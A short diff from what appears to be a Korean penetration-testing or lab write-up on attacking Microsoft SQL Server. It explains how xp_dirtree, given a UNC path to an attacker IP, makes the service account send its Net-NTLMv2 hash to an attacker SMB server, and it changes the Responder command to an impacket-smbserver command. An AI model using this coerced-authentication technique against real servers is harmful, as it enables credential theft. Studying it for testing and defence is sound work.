@@ -364,8 +364,8 @@ SELECT * FROM OPENROWSET(BULK 'C:\Users\Administrator\AppData\Roaming\Microsoft\
 `xp_dirtree`는 원래 디렉터리 목록을 보여주는 확장 프로시저인데, 인자로 UNC 경로(`\\공격자IP\share`)를 주면 SQL Server가 실제로 그 경로에 파일 I/O를 시도한다. 이때 **SQL Server 서비스 계정 자신이** 그 SMB 공유에 인증을 시도하면서 NTLM 핸드셰이크가 발생하고, 우리가 띄운 Responder/SMB 서버가 그 인증 시도를 가로채 Net-NTLMv2 해시를 받아낸다. `xp_subdirs`/`xp_fileexist`도 같은 원리로 동작한다. sysadmin이 아니어도 이 프로시저들이 PUBLIC 권한으로 열려 있는 경우가 많다.
 
 ```bash
-# 칼리에서 Responder 실행
-sudo responder -I eth0 -wv
+# 칼리에서 smb 서버 실행
+sudo impacket-smbserver share /tmp -smb2support -ip <Kali_IP>
 ```
 
 ```sql
